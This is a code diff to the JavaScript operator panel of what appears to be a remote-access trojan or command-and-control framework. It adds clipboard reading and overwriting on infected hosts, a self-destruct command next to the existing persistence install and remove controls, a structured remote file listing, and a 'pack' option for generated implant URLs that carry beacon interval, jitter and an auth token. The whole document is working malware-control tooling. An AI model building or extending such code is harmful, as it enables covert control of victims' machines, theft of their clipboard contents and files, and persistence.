@@ -279,11 +279,18 @@ function isWindows() {
 }
 function listFiles() {
   const p = $('#filePath').value.trim() || '.';
-  const cmd = isWindows()
-    ? "Get-ChildItem -Force '" + p + "' | Select-Object Mode,Length,LastWriteTime,Name | Format-Table -AutoSize | Out-String"
-    : "ls -la '" + p + "'";
   $('#fileOut').textContent = 'listing ' + p + ' …';
-  sendCommand('shell', cmd).then((r) => { if (r) $('#fileOut').textContent = r.data; });
+  sendCommand('list', p).then((r) => {
+    if (!r) return;
+    if (!r.ok) { $('#fileOut').textContent = r.data; return; }
+    try {
+      const items = JSON.parse(r.data);
+      const rows = (Array.isArray(items) ? items : [items]).map((x) =>
+        '<tr><td>' + (x.isDir ? '[DIR]' : '') + ' ' + esc(x.name) + '</td><td>' +
+        esc(x.size) + '</td><td>' + esc(x.modified) + '</td></tr>').join('');
+      $('#fileOut').innerHTML = '<table class="mini"><thead><tr><th>NAME</th><th>SIZE</th><th>MODIFIED</th></tr></thead><tbody>' + rows + '</tbody></table>';
+    } catch (err) { $('#fileOut').textContent = r.data; }
+  });
 }
 $('#fileList').addEventListener('click', listFiles);
 $('#fileDownloadBtn').addEventListener('click', () => {
@@ -313,6 +320,17 @@ $('#fileUploadBtn').addEventListener('click', () => {
   };
   rd.readAsDataURL(f);
 });
+
+function clipOperation(op) {
+  let arg = op;
+  if (op === 'set') {
+    const v = $('#clipValue').value;
+    arg = btoa(String.fromCharCode.apply(null, new TextEncoder().encode(v)));
+  }
+  sendCommand('clipboard', arg).then((r) => { if (r) $('#clipOut').textContent = r.data; });
+}
+$('#clipGet').addEventListener('click', () => clipOperation('get'));
+$('#clipSet').addEventListener('click', () => clipOperation('set'));
 
 /* ---------- screenshot ---------- */
 function captureShot() {
@@ -358,6 +376,9 @@ $('#procKill').addEventListener('click', () => {
 /* ---------- persistence ---------- */
 $('#persistInstall').addEventListener('click', () => sendCommand('persist').then((r) => { if (r) $('#persistOut').textContent = r.data; }));
 $('#persistRemove').addEventListener('click', () => sendCommand('unpersist').then((r) => { if (r) $('#persistOut').textContent = r.data; }));
+$('#selfDestruct').addEventListener('click', () => sendCommand('selfdestruct').then((r) => {
+  if (r) { $('#persistOut').textContent = r.data; toast(r.data, 'ok'); setTimeout(refreshSessions, 2000); }
+}));
 
 /* ---------- broadcast ---------- */
 function broadcast(cmd) {
@@ -380,6 +401,7 @@ function implantUrl() {
   p.searchParams.set('port', $('#impPort').value.trim() || '8443');
   p.searchParams.set('interval', $('#impInterval').value.trim() || '5');
   p.searchParams.set('jitter', $('#impJitter').value.trim() || '2');
+  p.searchParams.set('pack', $('#impPack').checked ? '1' : '0');
   p.searchParams.set('token', TOKEN);
   return p.toString();
 }
